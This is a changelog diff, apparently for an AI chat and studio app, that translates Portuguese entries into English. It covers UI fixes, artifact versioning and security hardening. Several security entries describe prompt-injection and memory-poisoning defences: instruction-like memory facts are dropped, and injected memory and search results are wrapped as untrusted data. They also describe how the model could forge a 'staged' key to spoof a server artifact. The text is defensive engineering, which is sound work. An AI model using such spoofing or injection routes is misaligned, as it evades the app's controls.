+  short windows. When opening a studio (presentation, spreadsheet or document) by keyboard, focus goes to the studio panel and,
+  on closing, returns to the card that opened it. All `placeholder`s now use the `--faint` color (minimum 4.5:1 contrast in
+  both themes). The cost text uses a single term in all three languages, "estimativa a preço de lista", and says that negotiated
+  discounts are not included. Hashed files in `/assets` now go out with `Cache-Control: public,
+  max-age=31536000, immutable`, and `index.html` with `no-cache`.
+- **Cleaner presentation editor on mobile and in the layer tree.** On narrow screens (such as 390 px), the notes
+  "Apresentador" label now sits above the text field, at full width, and is no longer cut off; on desktop the
+  layout does not change. In the layer tree, each row shows only the element's localized name: the raw HTML tag
+  (`section`, `div`, `h1`...) left the view and is still available as a hint when hovering over the row.
+- **Stable e2e tests on slow machines (CI).** Four tests depended on timing: the collapsed sidebar one
+  now moves the pointer away from the rail before checking that the panel is collapsed; the tools one uses a stateful
+  mocked policy (the tab rereads the policy after saving); the chart one waits for the bar colors to be painted;
+  and the slide editor one repeats the reads while the iframe is replaced. No product code changes.
+- **Stable e2e tests on slow machines (CI), second round.** The docked slide panel test (1440 px) waits for the sidebar to collapse before clicking beside the panel (before, the click landed on a sidebar conversation and navigated), and all
+  slide reads in the design editor go through a reader that tolerates the iframe being swapped. No product code changes.
+- **Switching conversations no longer loses unsaved edits in a studio.** When choosing another conversation in the
+  sidebar, opening "Nova conversa" (including inside a project, from Home, Projects or Agents), using "Criar com
+  Claude"
+  or going back/forward in the browser, any studio with unsaved work (presentation in edit mode or document) now goes
+  through its own Save / Discard / Cancel prompt before navigation. Cancel (or a save that fails) keeps the
+  conversation, the draft and the URL as they were; discarding or saving leads to the requested conversation. Studios
+  with no changes close without a prompt, as before. On browser Back/Forward, which cannot be cancelled, the open
+  conversation's URL is restored when the work is kept.
 
-- **Planilha: uma edição de IA aceita e ainda não salva também passa pelo aviso.** Se o salvamento falhou (ou ainda está em
-  andamento), trocar de conversa abre Salvar / Descartar edição / Continuar editando, em vez de perder a edição que só
-  existia na prévia. Dois ajustes na mesma navegação protegida: um segundo Voltar do navegador com o aviso aberto mantém a
-  URL da conversa em tela e segue o destino do primeiro quando a pessoa decide, e escolher a conversa que já está aberta
-  não pergunta nada.
+- **Spreadsheet: an accepted AI edit that is not yet saved also goes through the prompt.** If the save failed (or is
+  still in progress), switching conversations opens Save / Discard edit / Keep editing, instead of losing the edit
+  that only existed in the preview. Two adjustments in the same protected navigation: a second browser Back with the
+  prompt open keeps the on-screen conversation URL and follows the first one's destination when the person decides, and
+  choosing the conversation that is already open does not ask anything.
 
-- **Planilha: o X do cabeçalho (e Esc / Voltar no celular) também respeita o aviso.** Com uma edição de IA aceita ainda
-  salva pela metade ou com falha, fechar o estúdio abre o mesmo Salvar / Descartar edição / Continuar editando da
-  navegação; uma prévia nunca aceita continua fechando sem perguntar.
+- **Spreadsheet: the header X (and Esc / Back on mobile) also respects the prompt.** With an accepted AI edit still
+  half saved or failed, closing the studio opens the same Save / Discard edit / Keep editing as navigation; a preview
+  that was never accepted still closes without asking.
 - **Every answer of the Observability Center's `observability` and `shares` admin routes now sends `Cache-Control: private, no-store`.**
   The header is set by a middleware mounted before authentication and the admin check, so the 401 and 403 refusals, an unknown
   path's 404, invalid input, a timeout and an internal error carry it, not only the successful answers.
-- **Pedir um ajuste no chat não gera mais um segundo artefato.** `update_deck`, `update_spreadsheet` e `update_document` (e
-  um bloco de texto que nomeia `"of": "<id>"`) agora gravam a **próxima versão do mesmo artefato**, com o mesmo id, em vez
-  de uma cópia: a aba Artefatos mostra um item só. Vale igual em `/api/chat`, `/continue` e `/regenerate`. A versão
-  anterior fica guardada em `artifact_versions`.
-- **Uma edição que não pode ser aplicada é recusada, nunca copiada.** Se o artefato está sendo editado por outra edição
-  (`busy`), se você só pode ver (`read_only`), se foi apagado (`gone`) ou é de outra conversa (`other_chat`), a ferramenta
-  recusa antes de gastar qualquer coisa, um bloco escrito à mão no texto que nomeia esse artefato é descartado, e a
-  resposta (HTTP 200) traz o evento `artifact_edit_refused` antes de `blocks` e um aviso em pt, en ou es, gravado na
-  própria mensagem. Nada é criado, nenhuma versão é escrita e um rascunho não salvo não é selado. «Regenerar» é a nova
-  tentativa. Quem era membro de um projeto e pedia ao chat para editar o artefato de outro membro recebia, em silêncio,
-  uma cópia própria; agora recebe o aviso `read_only` e pode pedir a cópia de forma explícita.
-- **Um bloco escrito pelo modelo não consegue se passar por artefato gerado pelo servidor.** Depois que uma edição é
-  recusada, um bloco do mesmo tipo escrito à mão no texto é descartado; a exceção para o que uma ferramenta gerou deixou de
-  depender de uma chave `staged` dentro do JSON (que o modelo podia escrever com escape unicode ou chave duplicada e assim
-  criar um segundo artefato). O servidor agora guarda o texto exato dos blocos que ele mesmo injetou e só confia nesse
-  registro; qualquer chave `staged` vinda do modelo é ignorada e removida, seja qual for a grafia.
-- **A concessão não vence no meio de uma geração longa.** A renovação a cada 30 s só desiste quando a concessão foi
-  de fato perdida; um erro passageiro do banco é tentado de novo no próximo ciclo. A escrita final do turno libera a
-  concessão (o estúdio destrava assim que a versão é anunciada).
-- **O cliente espera o tempo que o servidor mandou.** A nova tentativa automática após um `409 <tipo>_busy` respeita
-  `retryAfterMs` entre 0,5 s e 120 s (o prazo da concessão), em vez de cortar em 30 s.
-- **Compartilhar versões de um artefato anterior ao histórico não deixa mais uma escrita parcial.** Se o share é recusado
-  depois de a v1 ter sido gravada (a linha de versão não apareceu), a transação é desfeita e o artefato volta a `version_no 0`,
-  com o mesmo 400 `share_versions_invalid`. `shareAccessOf` agora devolve o mesmo que `aip_share_access()` para papel
-  ausente ou nulo (`null`, sem assumir `view`). O rodapé do diálogo de compartilhar fica fixo ao rolar.
-- **O que se digita (ou envia) antes de a primeira carga terminar não se perde mais.** O compositor já aparece enquanto o boot
-  ainda busca o catálogo e a lista de conversas; ao terminar numa rota `#/chat` simples, o boot abria "uma conversa nova" por
-  cima: apagava o rascunho digitado nesse meio-tempo e, se a mensagem já tinha sido enviada, zerava a conversa e o id sob a
-  resposta em andamento (a trava `streaming` do fechamento do boot é sempre a do primeiro render). Agora o boot preserva o
-  rascunho e não reaplica a rota quando um turno já está em andamento (`client/src/app/hooks/useSessions.ts`). Era a causa do
-  timeout recorrente do E2E "a refused chat edit shows one live notice" no CI sob carga; testes de regressão em
-  `client/e2e/composer.spec.mjs` e `client/e2e/versions.spec.mjs`.
-- **Caixa de confiança alinhada.** Ícone, título e barrinhas ficam na mesma linha e no mesmo eixo vertical, também com
-  título longo que quebra em duas linhas (as regras de `.prose-chat h4` e `p` sobrescreviam as do cartão).
-- **Título da caixa de confiança com dois pontos em todos os idiomas.** Em português e espanhol o título saía sem o
-  "Confiança {nível}." com dois pontos que o inglês já tinha; agora é "Confiança: baixa." / "Confianza: baja." / "Confidence: low.",
-  sempre no idioma da interface (como o popover).
-- **O menu da conta recebe o foco ao abrir pelo avatar da barra lateral recolhida.** Aberto pelo teclado a partir do
-  avatar da barra recolhida, o menu fica dentro da gaveta de pré-visualização, que ainda está oculta no primeiro
-  quadro da animação; a chamada única de `focus()` caía num elemento oculto e o foco ficava fora do menu.
-  Agora o foco é tentado por alguns quadros até entrar no menu. Também estabilizamos o teste e2e do avatar
-  recolhido: com o ponteiro sobre a barra, a gaveta cobre o avatar e `click()` esperava para sempre (falhou na CI da
-  base); o teste agora cobre o caminho do ponteiro (clique onde a gaveta mostra a linha da conta) e o do teclado.
-- **O cronômetro da ferramenta agora conta a cada segundo.** Enquanto uma ferramenta roda no chat, o contador
-  avançava só a cada ~7 s, quando chegava um aviso de progresso do servidor. Agora ele conta no navegador, a partir
-  do início da chamada, e para no tempo final informado pelo servidor. Só o contador é redesenhado a cada
-  segundo (`client/src/lib/secondClock.ts`); o resto da mensagem não é tocado.
+- **Asking for a tweak in chat no longer creates a second artifact.** `update_deck`, `update_spreadsheet` and
+  `update_document` (and a text block that names `"of": "<id>"`) now write the **next version of the same artifact**,
+  with the same id, instead of a copy: the Artifacts tab shows a single item. This holds the same way in `/api/chat`,
+  `/continue` and `/regenerate`. The previous version is kept in `artifact_versions`.
+- **An edit that cannot be applied is refused, never copied.** If the artifact is being edited by another edit
+  (`busy`), if you can only view it (`read_only`), if it was deleted (`gone`) or belongs to another conversation
+  (`other_chat`), the tool refuses before spending anything, a hand-written block in the text that names that artifact
+  is discarded, and the response (HTTP 200) carries the `artifact_edit_refused` event before `blocks` and a notice in
+  pt, en or es, stored on the message itself. Nothing is created, no version is written and an unsaved draft is not
+  sealed. «Regenerar» is the retry. A project member who asked the chat to edit another member's artifact used to get
+  a copy of their own silently; now they get the `read_only` notice and can ask for the copy explicitly.
+- **A block written by the model cannot pass itself off as a server-generated artifact.** After an edit is refused, a
+  hand-written block of the same type in the text is discarded; the exception for what a tool generated no longer
+  depends on a `staged` key inside the JSON (which the model could write with a unicode escape or a duplicate key and
+  thereby create a second artifact). The server now keeps the exact text of the blocks it injected itself and trusts
+  only that record; any `staged` key coming from the model is ignored and removed, however it is spelled.
+- **The lease no longer expires in the middle of a long generation.** The renewal every 30 s only gives up when the
+  lease was actually lost; a transient database error is retried on the next cycle. The turn's final write releases
+  the lease (the studio unlocks as soon as the version is announced).
+- **The client waits as long as the server said.** The automatic retry after a `409 <tipo>_busy` respects
+  `retryAfterMs` between 0.5 s and 120 s (the lease deadline), instead of cutting it off at 30 s.
+- **Sharing versions of an artifact that predates history no longer leaves a partial write.** If the share is refused after
+  v1 was written (the version row did not appear), the transaction is rolled back and the artifact returns to
+  `version_no 0`, with the same 400 `share_versions_invalid`. `shareAccessOf` now returns the same as
+  `aip_share_access()` for an absent or null role (`null`, without assuming `view`). The share dialog footer stays fixed
+  when scrolling.
+- **What you type (or send) before the first load finishes is no longer lost.** The composer already appears while the boot
+  is still fetching the catalog and the chat list; on finishing on a plain `#/chat` route, the boot opened "uma conversa nova" on
+  top: it erased the draft typed in the meantime and, if the message had already been sent, reset the conversation and the id under the
+  reply in progress (the boot closure's `streaming` guard is always the one from the first render). Now the boot preserves the
+  draft and does not reapply the route when a turn is already in progress (`client/src/app/hooks/useSessions.ts`). It was the cause of the recurring
+  timeout of the E2E "a refused chat edit shows one live notice" in CI under load; regression tests in
+  `client/e2e/composer.spec.mjs` and `client/e2e/versions.spec.mjs`.
+- **Confidence box aligned.** Icon, title and little bars sit on the same line and the same vertical axis, also with a
+  long title that wraps onto two lines (the `.prose-chat h4` and `p` rules were overriding the card's).
+- **Confidence box title with a colon in every language.** In Portuguese and Spanish the title came out without the
+  "Confiança {nível}." colon that English already had; it is now "Confiança: baixa." / "Confianza: baja." / "Confidence: low.",
+  always in the interface language (like the popover).
+- **The account menu receives focus when opened from the collapsed sidebar's avatar.** Opened by keyboard from the
+  collapsed rail's avatar, the menu sits inside the preview drawer, which is still hidden on the first
+  frame of the animation; the single `focus()` call landed on a hidden element and focus stayed outside the menu.
+  Now focus is attempted for a few frames until it enters the menu. We also stabilized the e2e test for the collapsed
+  avatar: with the pointer over the bar, the drawer covers the avatar and `click()` waited forever (it failed on the base's
+  CI); the test now covers the pointer path (clicking where the drawer shows the account row) and the keyboard one.
+- **The tool timer now counts every second.** While a tool runs in chat, the counter
+  advanced only every ~7 s, when a progress notice arrived from the server. Now it counts in the browser, from
+  the start of the call, and stops at the final time reported by the server. Only the counter is redrawn every
+  second (`client/src/lib/secondClock.ts`); the rest of the message is untouched.
 
 ### Security
 
@@ -2807,334 +2844,336 @@ into this file, as one dated version section, at release time by
 - **TLS do Postgres com CA fixada (opt-in)**: `PG_SSL_CA` (PEM ou caminho) e
   `PG_SSL_REJECT_UNAUTHORIZED`. Padrão inalterado (criptografado, cadeia não verificada).
   Ver `SECURITY.md`.
-- **Documentos Office e pacotes de skills passam por um guard de ZIP antes de serem lidos (B31-1).** `.docx`,
-  `.xlsx` e `.pptx` anexados ao chat, e o `.zip`/`.skill` do upload de skills, eram abertos por mammoth, SheetJS,
-  JSZip sem teto de bytes inflados (bomba de ZIP). Agora um leitor yauzl conta os bytes reais, a razão de
-  compressão, o número de entradas e o total antes do parser; uma bomba vira a nota "[Falha ao ler …]" no anexo
-  (ou 400 no upload de skills) em vez de esgotar a memória do app. Tetos ajustáveis por `OOXML_MAX_*` e `ARCHIVE_MAX_*`.
-- **O guard de ZIP recusa mais caracteres de controle em nomes de membros (B31-3).** Antes só C0/DEL (U+0000-001F,
-  U+007F) recusavam o arquivo; um nome com U+0085 (NEL) passava e era gravado em `project_files.name`. Agora C1
-  (U+0080-009F), os separadores de linha/parágrafo (U+2028/2029) e os controles bidi (U+202A-202E, U+2066-2069) e os
-  caracteres invisíveis U+00AD, U+200B-200F e U+FEFF também recusam o ZIP inteiro com `zip_unsafe_path`.
-- **O fallback por usuário do Lakebase falha fechado sob um papel que ignora a RLS (G15).** Quando o service
-  principal não alcança o Lakebase e o app cai para o papel Postgres de quem chama, ele agora confere
-  `rolsuper` e `rolbypassrls` de `current_user` logo após conectar (uma vez por conexão). Se um dos dois for
-  verdadeiro (como a identidade que faz o deploy), a requisição é recusada com 503 e o trabalho nunca roda,
-  em vez de rodar fora das políticas. A checagem vale com credenciais do SP configuradas ou no Databricks Apps;
-  o desenvolvimento local contra um Postgres local não muda; não há configuração para desligá-la. Os
-  documentos (FAQ P5, modelo de ameaças G15, operações §6.10) foram atualizados em EN, pt-BR e es.
-- **A flag de admin sozinha não lê mais a trilha de auditoria nem o razão de uso (O1).** As políticas `aip_admin_read`
-  (`admin_audit`) e `aipa_admin_read` (`usage_ledger`) saem; a leitura de admin passa por quatro funções
-  `SECURITY DEFINER` (`aip_admin_list_audit`, `aip_admin_audit_count`, `aip_admin_bootstrap_seen`,
-  `aip_admin_ledger_rollup`) sobre a política `aipo_definer_read`. Nenhuma devolve conteúdo de chat ou de artefato
-  (só metadados). A migração 0046 é aditiva e reversível; reverta o código antes de reverter a migração.
-- **A leitura de metadados do administrador fica no banco.** Cinco tabelas ganham a política `aipo_definer_read`, que só vale dentro de
-  uma função `aip_admin_*` (SECURITY DEFINER) com o sinal de administrador ligado. Essas funções devolvem contagens e ids, nenhuma
-  coluna de conteúdo; o sinal sozinho continua sem ler linha alguma dessas tabelas.
-- **Respostas das rotas de compartilhamento do administrador não são guardadas em cache.** `GET /api/admin/shares` e
-  `POST /api/admin/shares/:id/revoke` respondem sempre com `Cache-Control: private, no-store`, inclusive nos erros e recusas.
-- **Rate limit por usuário**: cada usuário tem 120 requisições `/api` por minuto e 12 turnos de
-  modelo por minuto (chat, continue, regenerate, compact e os tweaks dos estúdios). Acima disso, a
-  resposta é `429` com `Retry-After`. A chave é a identidade que o proxy do Apps encaminha
-  (`x-forwarded-email`), não o IP. Ajustável por `RATE_LIMIT_API_PER_MIN` e
-  `RATE_LIMIT_TURNS_PER_MIN` (`0` desliga) (`server/middleware/rateLimit.js`).
-- **Limites de corpo por classe de rota**: uma tabela explícita em `server/middleware/security.js`
-  dá a cada rota de escrita a sua classe, e um teste falha quando uma rota nova não escolhe a dela.
-  JSON até 1 MB por padrão (antes 40 MB em todas as rotas); 40 MB na importação/atualização de
-  design system; 48 MiB nas escritas do estúdio que levam slides, notas e imagens como `data:`
-  (salvar, editar por IA e exportar o deck; editar a planilha por IA — medido: export de 40 slides
-  com fundo de marca em cada um = 25,6 MB; edição por IA com 4 imagens de 6 MiB e uma nota de 9 MiB
-  = 45,4 MB); 4 MB no salvamento de planilha. Upload de skill limitado a 5 MB
-  e 1 arquivo (o do chat continua 80 MB / 10 arquivos). Acima do limite: `413`. Ajustável por
-  `BODY_LIMIT_JSON`, `BODY_LIMIT_DECK_TEMPLATES`, `BODY_LIMIT_STUDIO_MEDIA` e `BODY_LIMIT_WORKBOOK`.
-  O limite vale também quando outro parser já leu o corpo (o `express.json` do boot AppKit): aí ele
-  é checado pelo `Content-Length` declarado, e um corpo JSON sem `Content-Length` (chunked) recebe
-  `411`. No boot legado o `body-parser` conta o próprio stream.
-- **Anexos da edição por IA uma vez só**: o estúdio de deck enviava cada imagem raster duas vezes
-  (`dataUrl` e `visionUrl` iguais), e três fotos de 5 MiB já passavam de 40 MiB (`413`). Agora a
-  imagem raster vai uma vez (o servidor usa o original como canal de visão) e só um SVG manda a
-  cópia raster. Os anexos de um pedido têm um orçamento total de 34M caracteres
+- **Office documents and skill packages go through a ZIP guard before being read (B31-1).** `.docx`,
+  `.xlsx` and `.pptx` attached to the chat, and the `.zip`/`.skill` of the skills upload, were opened by mammoth,
+  SheetJS, JSZip with no cap on inflated bytes (ZIP bomb). Now a yauzl reader counts the real bytes, the
+  compression ratio, the number of entries and the total before the parser; a bomb becomes the note "[Falha ao ler …]"
+  on the attachment (or 400 on the skills upload) instead of exhausting the app's memory. Caps are tunable through
+  `OOXML_MAX_*` and `ARCHIVE_MAX_*`.
+- **The ZIP guard refuses more control characters in member names (B31-3).** Before, only C0/DEL (U+0000-001F,
+  U+007F) refused the file; a name with U+0085 (NEL) got through and was written to `project_files.name`. Now C1
+  (U+0080-009F), the line/paragraph separators (U+2028/2029), the bidi controls (U+202A-202E, U+2066-2069) and the
+  invisible characters U+00AD, U+200B-200F and U+FEFF also refuse the whole ZIP with `zip_unsafe_path`.
+- **The Lakebase per-user fallback fails closed under a role that bypasses RLS (G15).** When the service
+  principal cannot reach Lakebase and the app falls back to the caller's Postgres role, it now
+  checks `rolsuper` and `rolbypassrls` of `current_user` right after connecting (once per connection). If either is
+  true (like the identity that does the deploy), the request is refused with 503 and the work never runs,
+  instead of running outside the policies. The check applies with SP credentials configured or on Databricks Apps;
+  local development against a local Postgres does not change; there is no setting to turn it off. The
+  documents (FAQ P5, threat model G15, operations §6.10) were updated in EN, pt-BR and es.
+- **The admin flag alone no longer reads the audit trail or the usage ledger (O1).** The policies `aip_admin_read`
+  (`admin_audit`) and `aipa_admin_read` (`usage_ledger`) are removed; admin reads go through four
+  `SECURITY DEFINER` functions (`aip_admin_list_audit`, `aip_admin_audit_count`, `aip_admin_bootstrap_seen`,
+  `aip_admin_ledger_rollup`) over the `aipo_definer_read` policy. None returns chat or artifact content
+  (metadata only). Migration 0046 is additive and reversible; revert the code before reverting the migration.
+- **The admin's metadata read stays in the database.** Five tables gain the `aipo_definer_read` policy, which only applies
+  inside an `aip_admin_*` function (SECURITY DEFINER) with the admin signal on. These functions return counts and ids, no
+  content column; the signal alone still reads no row from these tables.
+- **Responses of the admin share routes are not cached.** `GET /api/admin/shares` and
+  `POST /api/admin/shares/:id/revoke` always respond with `Cache-Control: private, no-store`, including on errors and refusals.
+- **Per-user rate limit**: each user gets 120 `/api` requests per minute and 12 model turns per
+  minute (chat, continue, regenerate, compact and the studio tweaks). Above that, the response is
+  `429` with `Retry-After`. The key is the identity the Apps proxy forwards (`x-forwarded-email`),
+  not the IP. Tunable through `RATE_LIMIT_API_PER_MIN` and `RATE_LIMIT_TURNS_PER_MIN` (`0` turns it
+  off) (`server/middleware/rateLimit.js`).
+- **Body limits per route class**: an explicit table in `server/middleware/security.js` gives each
+  write route its class, and a test fails when a new route does not pick one. JSON up to 1 MB by
+  default (previously 40 MB on every route); 40 MB on design system import/update; 48 MiB on the
+  studio writes that carry slides, notes and images as `data:` (save, edit by AI and export the
+  deck; edit the spreadsheet by AI — measured: exporting 40 slides with a brand background on each
+  = 25.6 MB; an AI edit with 4 images of 6 MiB and one 9 MiB note = 45.4 MB); 4 MB on spreadsheet
+  save. Skill upload is limited to 5 MB and 1 file (chat uploads stay at 80 MB / 10 files). Above
+  the limit: `413`. Tunable through `BODY_LIMIT_JSON`, `BODY_LIMIT_DECK_TEMPLATES`,
+  `BODY_LIMIT_STUDIO_MEDIA` and `BODY_LIMIT_WORKBOOK`. The limit also applies when another parser
+  has already read the body (the AppKit boot's `express.json`): there it is checked against the
+  declared `Content-Length`, and a JSON body without `Content-Length` (chunked) gets `411`. In the
+  legacy boot, `body-parser` counts the stream itself.
+- **AI-edit attachments only once**: the deck studio sent each raster image twice (identical
+  `dataUrl` and `visionUrl`), and three 5 MiB photos already exceeded 40 MiB (`413`). Now a raster
+  image is sent once (the server uses the original as the vision channel) and only an SVG sends the
+  raster copy. The attachments of a request share a total budget of 34M characters
   (`client/src/lib/promptImages.js`).
-- **Parser do AppKit em 64 MB** (`server/appkit.js`, constante `APPKIT_BODY_LIMIT`): ele roda antes de
-  toda rota e precisa admitir a maior classe (48 MiB); um teste impede que uma classe passe dele. Sob
-  o boot AppKit esse é o teto de memória por requisição; os limites por rota continuam valendo pelo
-  `Content-Length` (413) e pelo 411 no chunked.
-- **CSP em modo report-only e `Permissions-Policy`**: toda resposta leva a política alvo em
-  `Content-Security-Policy-Report-Only` (nada é bloqueado ainda) e
-  `Permissions-Policy: microphone=(self), camera=()`. As violações chegam em `POST /api/csp-report`
-  e viram uma linha JSON por violação, sem query string, amostra nem identidade, com teto por
-  usuário (`CSP_REPORT_PER_MIN`, padrão 60). A CSP aplicada de antes não mudou.
-- **CSRF**: `Sec-Fetch-Site: cross-site` agora é sempre recusado com 403 em escritas de `/api`,
-  mesmo quando o `Origin` coincide com o host (`server/csrfGuard.js`).
-- **Markdown das mensagens passa pelo `stripUnsafeMarkdownHtml`** (`shared/markdownSafety.js`), o mesmo
-  filtro dos documentos: texto da resposta, pergunta e resultado de ferramenta têm HTML bruto escapado
-  e links `javascript:` (e outros esquemas inseguros) trocados por `#` antes do ReactMarkdown. Código
-  em bloco e em linha fica intacto (`<div>` continua `<div>`). Defesa em profundidade: o ReactMarkdown
-  já não renderiza HTML bruto.
-- **Isolamento entre usuários garantido pelo banco (row-level security, migração 0003)**: as 20
-  tabelas do app no schema `ai_prism` têm `ENABLE` + `FORCE ROW LEVEL SECURITY`. O app conecta com
-  um único papel Postgres (o service principal, que não é dono das tabelas e não tem `BYPASSRLS`) e
-  toda query roda dentro de `withTx` (`server/db/pool.js`), que define `app.user_email` e
-  `app.is_admin` só naquela transação; sem identidade, nenhuma linha (as políticas leem a
-  identidade com `NULLIF(…, '')`, então nem uma linha com dono vazio fica visível ou gravável sem
-  identidade). Tabelas por usuário: só as
-  linhas de quem chama (direto ou via `chat_sessions`); modelos de DS e skills: próprias ou
-  globais, e global só se grava com a flag de admin; admins, catálogo MCP, política de tools e
-  catálogo de modelos: leitura livre, escrita só com a flag. A flag só é ligada pelo servidor
-  depois de `requireAdmin`/`isAdmin`, nunca por cabeçalho, e não abre linhas próprias de outros
-  usuários. Os `WHERE user_email` continuam nas queries (defesa em profundidade).
-- **Uma recusa da política não rebaixa a identidade**: um erro de RLS (42501, "row-level
-  security") é classificado como `policy` e sobe como erro, sem cair para a identidade do usuário
-  e sem pedir uma execução de grants.
-- O resultado de toda busca vem num envelope fixo de conteúdo externo não confiável, com os
-  marcadores neutralizados dentro do texto do provedor. Logs de busca não trazem consulta,
-  resultado nem erro do provedor. O MCP Service designado para a busca continua recusado em toda
-  conexão de usuário (credencial compartilhada); com a tool nativa ativa, conexões do usuário a
-  esse serviço ou a `system.ai.web_search` são ignoradas no turno. Detalhes em
-  `docs/security-threat-model.md` (G12, G14).
-- **MCP: credencial por usuário também ao conectar por nome.** Todo MCP Service que um usuário
-  conecta (do catálogo ou digitado como `catalogo.schema.servico`) passa pela classificação de
-  credencial de `server/mcpCredentials.js`. Serviço com **credencial compartilhada** (a mesma
-  para todos, ex.: bearer token, OAuth M2M) é **recusado** com HTTP 403, código
-  `mcp_shared_credential` e o motivo legível. A regra falha fechada: metadados ilegíveis ou erro
-  na verificação também recusam (`mcp_credential_unverified`, `mcp_credential_check_failed`).
-  A checagem roda ao conectar, ao verificar uma conexão salva (que fica marcada como sem
-  permissão) e na busca: o candidato por nome recusado aparece com o motivo e some do seletor de
-  ferramentas. A listagem de Conexões MCP não abre sessão MCP (aquecimento do cache de tools) com
-  conexão recusada ou marcada como sem permissão. O erro nunca traz a credencial; só a classe fica em cache (60 s, por processo).
-  Limite conhecido: uma conexão salva antes desta regra continua no chat até ser removida (a
-  checagem por turno depende de `server/turn.js`, de outra tarefa). Documentado em
-  `docs/mcp-connections.md` (pt-BR, inglês e espanhol).
-- **Admissão de credencial também no turno.** Toda tool MCP oferecida ao modelo agora vem de uma
-  conexão que passa pela mesma regra do conectar (sem credencial compartilhada, sem credencial não
-  verificada). Uma conexão salva antes da regra — ou uma referência gravada direto na sessão — a um
-  MCP Service com credencial compartilhada não oferece nenhuma tool, em `/api/chat`, `/continue`
-  e `/regenerate`. Isso inclui o MCP Service designado para a busca na web quando a tool nativa
-  está desligada: ele só é usado pela própria `web_search`, nunca com a lista inteira de tools do
-  servidor.
-- O turno só lê o cache da admissão (nunca espera uma verificação): serviço do catálogo com classe
-  confirmada passa direto; um serviço conectado por nome ainda não verificado fica de fora naquele
-  turno e é verificado em segundo plano, valendo a partir do turno seguinte. A classe em cache vale
-  10 minutos no turno.
-- **Orçamentos de entrada do estúdio de deck**: o salvamento e a edição por IA do deck agora recusam
-  uma nota do apresentador acima de 9 MiB (bytes UTF-8, por slide), mais de 4 imagens anexadas ou
-  uma imagem acima de 6 MiB decodificada (um SVG conta também a sua cópia raster). A resposta é `413`
-  com `code` e `limit`, antes de ler o deck ou chamar um modelo; antes a imagem a mais ou grande
-  demais era descartada em silêncio e a nota não tinha teto (`server/routes/decks.js`).
-- **`studioMedia` derivado desses tetos**: a classe de corpo do estúdio cai de 48 MiB para 46 MiB,
-  a edição por IA nos tetos (4 × 6 MiB + uma nota de 9 MiB + 40 slides cheios = 45,4 MB) mais ~6% de
-  folga. O export nativo (25,6 MB em 40 slides) e o parser do AppKit (64 MB) não mudam.
-  `BODY_LIMIT_STUDIO_MEDIA` continua ajustável.
-- **Hash do ator da trilha de auditoria com chave** (`server/audit.js`): o `actor_hash` (e o alvo usuário)
-  de `admin_audit` passa a ser `h2:` + os 12 primeiros hex de HMAC-SHA256 do e-mail em minúsculas, com a
-  chave do novo segredo `APP_AUDIT_HASH_KEY` (`bundle/optional/audit-hash-key-secret.yml.example`, ligado
-  por `valueFrom: 'audit-hash-key'` no `app.yaml`). Sem a chave, o app mantém o sha256 sem sal de antes e
-  registra um aviso único no boot. O esquema mudou em 2026-11-19: linhas sem o prefixo `h2:` são do esquema
-  legado e ficam como estão (sem migração). O `user_hash` dos logs não muda.
-- **Concessão do primeiro admin auditada** (`recordBootstrapAdminSeeds`, chamada por `ensureSchema`): o job
-  `bundle/auto_config.py` semeia o deployer antes de o app migrar (a `admin_audit` ainda não existe numa
-  instalação nova), então o app grava a linha `admins.add` dessa concessão logo depois das migrações (ator
-  `auto-config`, alvo com hash, host do workspace, sem e-mail), uma vez por concessão.
-- **G8 fechada** no modelo de ameaças (`docs/security-threat-model.md`, pt-BR e es), com evidência
-  arquivo:linha; `docs/fleet-governance.md` (pt-BR e es) deixa de dizer que o app não tem trilha própria
-  e aponta a `admin_audit`.
-- **E-mail do deployer mascarado na saída do job** (`bundle/auto_config.py`): as três linhas que imprimiam o
-  e-mail do admin inicial em claro (status inicial, confirmação da semente, configuração resolvida) agora
-  mostram só a forma mascarada `d***@dominio` (`_mask_email`).
-- **Nova fronteira de confiança: compartilhamento** (`docs/security-threat-model.md`, TB9). A pertinência é
-  decidida no banco (`ai_prism.aip_project_rank`, políticas `aipj_*` sob RLS): um não-membro, inclusive admin
-  do app, não lê nada de um projeto (404); identidade vazia nunca casa; uma política **restritiva** em
-  `chat_sessions` faz quem sai do projeto perder as conversas dele, inclusive as que criou; um gatilho impede
-  trocar o dono (`user_email`) de uma sessão. Nenhuma identidade é exceção: a varredura de retenção não
-  lê nem apaga conversas de projeto (elas ficam fora da retenção por idade e saem com o projeto). Provado com SQL cru como o papel do app em
-  `server/isolation.projects.test.js` e pela matriz de permissões em `tests/routes/projects.test.mjs`.
-- **Grupos falham fechado**: os grupos SCIM do chamador vão para cada transação (`app.user_groups`,
-  `withTx`); só um 200 completo de SCIM `/Me` conta; 206, lista paginada, entrada malformada, erro, timeout (3 s) ou resposta inesperada = nenhum grupo, e um grupo nunca dá
-  acesso que não pôde ser provado.
-- **Temas sensíveis** (saúde, política, religião, finanças pessoais): a extração nunca os guarda (pela
-  categoria e por um filtro de palavras em EN/pt-BR/es); uma entrada sensível digitada pelo usuário só
-  entra no prompt com o consentimento **naquela entrada** (`sensitiveOptIn`), checado no SQL da leitura
-  e de novo antes de montar o bloco. Mudar a categoria zera o consentimento, e um `CHECK` impede o
-  consentimento numa entrada não sensível.
-- **Sem instrução plantada na memória:** a extração descarta fato que pareça instrução ao assistente
-  ou que traga link ou endereço, e o modelo precisa marcar cada fato como `sensitive: false` (sem a
-  marca, o fato cai). "Esquecer tudo" vence uma extração em andamento em qualquer instância: grava
-  `user_memory_state.forgot_at` sob o lock da linha do usuário, e a gravação da extração, sob o mesmo
-  lock, não grava nada se houve um "esquecer tudo" depois da leitura de memória do turno. Os dois
-  horários vêm sempre do relógio do banco (sem a leitura do turno, a extração lê `clock_timestamp()`
-  antes de chamar o modelo; o relógio do app nunca é usado), e a margem de 5 s só cobre um "esquecer
-  tudo" simultâneo a essa leitura, a favor de esquecer. A leitura da memória no turno
-  tem timeout de 1,5 s e, se falhar, o turno segue sem o bloco.
-- **O bloco injetado é tratado como dado, não instrução:** cabeçalho fixo de conteúdo não confiável,
-  marcadores de abertura e fechamento, cada entrada numa linha só, com quebras de linha e marcadores
-  neutralizados. O texto da memória nunca vai para o log.
-- **Kill-switch do admin:** a chave `memory` da política de ferramentas (`PUT /api/admin/tool-policy/memory`)
-  desligada interrompe a extração (sem chamada ao modelo), a injeção e a listagem (403
-  `memory_disabled`); apagar continua possível. A checagem é lida na mesma consulta das entradas, sem cache.
-- **Identidade de manutenção restrita** (migração 0007): a varredura usa `app.maintenance = 'on'` local à
-  transação, sem identidade de usuário, e as políticas de RLS só lhe dão as conversas já expiradas e os
